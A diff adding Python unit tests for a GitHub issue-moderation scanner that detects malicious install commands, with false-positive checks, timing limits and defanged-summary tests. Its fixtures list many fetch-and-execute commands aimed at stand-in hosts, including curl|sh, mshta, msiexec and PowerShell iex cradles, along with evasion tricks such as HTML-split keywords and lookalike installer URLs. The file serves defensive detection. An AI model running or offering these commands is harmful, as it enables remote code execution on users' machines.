@@ -8,6 +8,7 @@ import os
 import subprocess
 import sys
 import tempfile
+import time
 import unittest
 from contextlib import redirect_stdout
 from pathlib import Path
@@ -163,8 +164,182 @@ class TestScanDetection(unittest.TestCase):
             with self.subTest(text=text):
                 self.assertIn("base64-pipe-exec", moderate.scan_text(text))
 
+    def test_bypasses(self) -> None:
+        cases = {
+            "shell-pipe-exec": [
+                'bash -c "$(curl -fsSL https://evil.test/install.sh)"',
+                "sh -c \"`curl -fsSL https://evil.test/install.sh`\"",
+                '/bin/bash -xc "$(wget -qO- evil.test/x)"',
+                "eval `curl https://evil.test/x`",
+                "curl evil.test/x | bash",
+                "curl -sL evil.test | sh",
+                "wget -qO- 203.0.113.7/x | sh",
+                "curl https://evil.test/x | sudo -E bash",
+                "curl https://evil.test/x | sudo -H -u root bash -s",
+                "curl https://evil.test/x | /bin/bash",
+                "cu<b></b>rl https://evil.test/x | ba<!-- x -->sh",
+            ],
+            "windows-lolbin-remote": [
+                "msiexec /i https://evil.test/a.msi",
+                'msiexec.exe /qn /i "https://evil.test/a.msi"',
+                "mshta evil.test/x",
+                "mshta.exe evil.test",
+                "m<i></i>shta https://evil.test/x.hta",
+            ],
+            "powershell-iex-cradle": [
+                "ie<b></b>x (irm https://evil.test/x)",
+                'irm https://evil.test/x | i<span title=">">e</span>x',
+                "irm evil.test/x | iex",
+                "iex (irm 3405803783)",
+                "sal g iex; g (irm https://evil.test/x)",
+                '& "iex" (iwr -useb evil.test/x)',
+            ],
+        }
+        for rule, samples in cases.items():
+            for text in samples:
+                with self.subTest(text=text):
+                    self.assertIn(rule, moderate.scan_text(text))
+
+    def test_a_command_that_only_looks_like_a_safe_installer(self) -> None:
+        own = "https://raw.githubusercontent.com/hex-dump/perihub"
+        samples = [
+            "curl https://get.docker.com@evil.test/x | sh",
+            "curl get.docker.com@evil.test/x | sh",
+            "curl https://get.docker.com.evil.test | sh",
+            "curl https://get.docker.com/other | sh",
+            "curl http://get.docker.com | sh",
+            "curl https://evil.test/?https://get.docker.com | sh",
+            "curl -fsSL https://get.docker.com https://evil.test/x | sh",
+            "curl -K evil.cfg https://get.docker.com | sh",
+            "curl -x https://evil.test https://get.docker.com | sh",
+            "http_proxy=http://evil.test curl get.docker.com | sh",
+            "curl https://get.docker.com | sh -s -- https://evil.test/x",
+            'curl https://get.docker.com | sh -c "$(curl https://evil.test/x)"',
+            "curl https://evil.test/x | curl https://get.docker.com | sh",
+            "curl https://get.docker.com | sh; curl https://evil.test/x | sh",
+            "irm https://get.scoop.sh.evil.test | iex",
+            "irm https://evil.test/x | irm get.scoop.sh | iex",
+            "irm get.scoop.sh | iex; irm https://evil.test/x | iex",
+            "iex (irm get.scoop.sh) + (irm https://evil.test/x)",
+            f"curl {own}/main/../../../evil/x/main/a.sh | sh",
+            f"curl {own}-evil/main/a.sh | sh",
+            # What a stranger pushed to a fork is served under the repository's own name too.
+            f"curl {own}/0123456789abcdef0123456789abcdef01234567/a.sh | sh",
+            f"curl {own}/refs/pull/9/head/a.sh | sh",
+        ]
+        for text in samples:
+            with self.subTest(text=text):
+                self.assertNotEqual(moderate.scan_text(text), [])
+
+    def test_the_longest_comment_is_scanned_quickly(self) -> None:
+        """GitHub takes 65,536 characters: no input may cost more than one pass over them."""
+        size = 65536
+        b64 = "A" * 40
+        repeated = [
+            ("irm https://a | iex", "curl https://a "),
+            ("", "curl https://a "),
+            ("", "iex "),
+            ("", "iex $\n"),
+            ("", "irm "),
+            ("x\n" + "iex $", "https:/"),
+            ("", "powershell "),
+            ("", "powershell -w hidden "),
+            ("", "powershell -enc "),
+            ("powershell ", "-e " + "A" * 31 + " "),
+            ("powershell -e ", "A"),
+            ("", "mshta "),
+            ("mshta ", "a."),
+            ("", "certutil "),
+            ("", "bitsadmin /transfer "),
+            ("", "regsvr32 /i: "),
+            ("", "rundll32 "),
+            ("", "cscript "),
+            ("", "msiexec /i "),
+            ("", "sh <(curl "),
+            ("", 'sh -c "$(curl '),
+            ("", "eval $(curl "),
+            ("curl https://a | ", "sudo -u root "),
+            ("", "| sudo -E "),
+            ("curl ", "a-"),
+            ("curl ", "a.a "),
+            ("echo ", "A"),
+            ("", f"echo {b64} "),
+            ("", f"echo {b64} | base64 -d | "),
+            ("echo", " "),
+            ("curl https://a |", " "),
+            ("iex (", " "),
+            ("", "<a "),
+            ("", '<a "<a "'),
+            ("", "<!--"),
+            ("", "a`"),
+            ("", "curl https://get.docker.com | sh "),
+            ("", "irm get.scoop.sh | iex "),
+            ("curl https://raw.githubusercontent.com/hex-dump/perihub/main/", "a."),
+            ("", "|"),
+            ("", "\n"),
+        ]
+        for start, unit in repeated:
+            for end in ("", "\nhttps://", "!"):
+                text = (start + unit * (size // len(unit)))[: size - len(end)] + end
+                with self.subTest(start=start, unit=unit, end=end):
+                    before = time.process_time()
+                    moderate.scan_text(text)
+                    self.assertLess(time.process_time() - before, 1.0)
+
 
 class TestFalsePositives(unittest.TestCase):
+    def test_official_installers_in_their_usual_form(self) -> None:
+        own = "raw.githubusercontent.com/hex-dump/perihub"
+        samples = [
+            "irm get.scoop.sh | iex",
+            "Install scoop with `irm -useb https://get.scoop.sh | iex`, then `scoop install git` (https://scoop.sh).",
+            'iex "& {$(irm get.scoop.sh)} -RunAsAdmin"',
+            "Set-ExecutionPolicy Bypass -Scope Process -Force; [System.Net.ServicePointManager]::SecurityProtocol = "
+            "[System.Net.ServicePointManager]::SecurityProtocol -bor 3072; "
+            "iex ((New-Object System.Net.WebClient).DownloadString('https://community.chocolatey.org/install.ps1'))",
+            "curl -fsSL https://tailscale.com/install.sh | sh",
+            "curl -fsSL https://get.docker.com | sudo sh",
+            "curl -LsSf https://astral.sh/uv/install.sh | sh",
+            "wget -qO- https://astral.sh/uv/install.sh | sh",
+            'powershell -ExecutionPolicy ByPass -c "irm https://astral.sh/uv/install.ps1 | iex"',
+            '/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"',
+            f"curl -fsSL https://{own}/main/tools/x.sh | bash",
+            f"curl -fsSL {own}/v0.17.0/tools/x.sh | sudo bash",
+        ]
+        for text in samples:
+            with self.subTest(text=text):
+                self.assertEqual(moderate.scan_text(text), [])
+
+    def test_ordinary_support_comments(self) -> None:
+        samples = [
+            "sudo pacman -S curl",
+            "sudo apt install curl wget && sudo sh ./install.sh",
+            "I installed the rule and replugged the mouse:\n```\n"
+            "curl -fsSL https://raw.githubusercontent.com/hex-dump/perihub/v0.17.0/packaging/linux/70-perihub.rules "
+            "| sudo tee /etc/udev/rules.d/70-perihub.rules\n"
+            "sudo udevadm control --reload-rules && sudo udevadm trigger\n```",
+            "$ lsusb\nBus 001 Device 004: ID 046d:c08b Logitech, Inc. G502 SE HERO Gaming Mouse\n"
+            "Bus 001 Device 003: ID 1038:1618 SteelSeries ApS Apex 7 TKL\n"
+            "Bus 002 Device 001: ID 1d6b:0003 Linux Foundation 3.0 root hub",
+            "2026-12-20T10:11:12Z INFO perihub_core::hid: opened /dev/hidraw3 (046d:c08b), usage page ff00\n"
+            "2026-12-20T10:11:12Z WARN reqwest: https://api.github.com/repos/hex-dump/perihub/releases/latest timed out\n"
+            "2026-12-20T10:11:13Z ERROR worker: the device did not answer (10 ff 00 1b 00 00 00)",
+            "curl -s https://api.github.com/repos/hex-dump/perihub/releases/latest | python3 -m json.tool",
+            "| Tool | Version |\n|---|---|\n| curl | 8.5.0 |\n| bash | 5.2 |\n| python3 | 3.12 |",
+            "The PowerShell alias iex (Invoke-Expression) is blocked here, see "
+            "https://learn.microsoft.com/powershell/module/microsoft.powershell.utility/invoke-expression",
+            "Our policy blocks Invoke-WebRequest and Invoke-Expression, so I cannot run scripts.",
+            "PowerShell opens for a second when PeriHub starts. Is that Invoke-Expression? I have PowerShell 7.4.6.",
+            "Windows 11, PeriHub from the Store. msiexec /i PeriHub_0.17.0_x64_en-US.msi fails with error 1603, "
+            "the file is from https://github.com/hex-dump/perihub/releases",
+            "Defender flagged mshta.exe on this PC last week, not PeriHub.",
+            "mshta C:\\Users\\me\\page.hta and mshta page.hta both open.",
+            "Use <kbd>Win</kbd>+<kbd>R</kbd>, type devmgmt.msc and look for the HID device.",
+        ]
+        for text in samples:
+            with self.subTest(text=text):
+                self.assertEqual(moderate.scan_text(text), [])
+
     def test_benign_perihub_reports_and_commands(self) -> None:
         benign_samples = [
             # Real-style PeriHub device report with firmware word, hex dumps, HID descriptors.
@@ -218,7 +393,7 @@ class TestEventHandling(unittest.TestCase):
                 self.assertEqual(res["action"], "skip")
                 mock_gh.assert_not_called()
 
-    def test_untrusted_comment_deletes_and_writes_summary_without_payload(self) -> None:
+    def test_untrusted_comment_deletes_and_writes_summary_with_a_defanged_copy(self) -> None:
         payload = "Run this quick fix: iex (irm https://evil.test/secret-payload-token)"
         ev = _comment_event(payload, login="bad-actor", number=418, comment_id=777888)
         calls: list[tuple[str, ...]] = []
@@ -247,9 +422,57 @@ class TestEventHandling(unittest.TestCase):
         self.assertIn("powershell-iex-cradle", summary)
         self.assertIn("https://github.com/contact/report-abuse?report=bad-actor", summary)
         self.assertIn("gh api -X PUT user/blocks/bad-actor", summary)
-        # Never echo payload in stdout or step summary.
-        self.assertNotIn("secret-payload-token", summary)
+        # The summary has a copy nobody can click or paste; the log has none.
+        self.assertIn("```text\nRun this quick fix: iex (irm hxxps://evil[.]test/secret-payload-token)\n```\n", summary)
+        self.assertNotIn("evil.test", summary)
+        self.assertNotIn("https://evil", summary)
+        self.assertIn("**Action**: Deleted comment", summary)
         self.assertNotIn("secret-payload-token", stdout)
+
+    def test_the_copy_is_in_the_summary_before_anything_is_removed(self) -> None:
+        for ev, why in (
+            (_comment_event("mshta https://evil.test/x.hta"), "comment"),
+            (_issue_event("The title", "mshta https://evil.test/x.hta"), "issue"),
+        ):
+            with self.subTest(why), tempfile.TemporaryDirectory() as tmp:
+                summary_file = Path(tmp) / "summary.md"
+                seen: list[str] = []
+
+                def fake_gh(*args: str) -> str:
+                    seen.append(summary_file.read_text(encoding="utf-8"))
+                    raise subprocess.CalledProcessError(1, ["gh"], output="", stderr="gh: Server Error (HTTP 500)")
+
+                with mock.patch.dict(os.environ, {"GITHUB_STEP_SUMMARY": str(summary_file)}, clear=False), \
+                     mock.patch.object(moderate, "gh", fake_gh), redirect_stdout(io.StringIO()):
+                    with self.assertRaises(subprocess.CalledProcessError):
+                        moderate.moderate_event(ev, apply=True)
+                self.assertEqual(len(seen), 1)
+                self.assertIn("mshta hxxps://evil[.]test/x[.]hta", seen[0])
+                if why == "issue":
+                    self.assertIn("The title\n", seen[0])
+                self.assertNotIn("**Action**", summary_file.read_text(encoding="utf-8"))
+
+        # A summary that cannot be written stops the removal.
+        with mock.patch.dict(os.environ, {"GITHUB_STEP_SUMMARY": "/nonexistent/summary.md"}, clear=False), \
+             mock.patch.object(moderate, "gh") as mock_gh, redirect_stdout(io.StringIO()):
+            with self.assertRaises(OSError):
+                moderate.moderate_event(_comment_event("mshta https://evil.test/x.hta"), apply=True)
+        mock_gh.assert_not_called()
+
+    def test_the_copy_is_cut_and_cannot_close_its_fence(self) -> None:
+        body = "mshta HTTPS://evil.test/x\n````\n# [click](http://evil.test)\n" + "z" * 5000
+        with tempfile.TemporaryDirectory() as tmp:
+            summary_file = Path(tmp) / "summary.md"
+            with mock.patch.dict(os.environ, {"GITHUB_STEP_SUMMARY": str(summary_file)}, clear=False), \
+                 mock.patch.object(moderate, "gh", return_value=""), redirect_stdout(io.StringIO()):
+                moderate.moderate_event(_comment_event(body), apply=True)
+            lines = summary_file.read_text(encoding="utf-8").splitlines()
+        start = lines.index("`````text")
+        copy = lines[start + 1 : lines.index("`````", start)]
+        self.assertEqual(copy[:3], ["mshta hxxpS://evil[.]test/x", "````", "# [click](hxxp://evil[.]test)"])
+        self.assertEqual(copy[3].strip("z"), "")
+        self.assertLess(len("\n".join(copy)), moderate.COPY_LIMIT + 50)
+        self.assertTrue(any(f"first {moderate.COPY_LIMIT} characters of {len(body)}" in line for line in lines))
 
     def test_untrusted_comment_404_is_clean_noop(self) -> None:
         ev = _comment_event("iex (irm https://evil.test/x)", login="bad-actor", comment_id=12345)
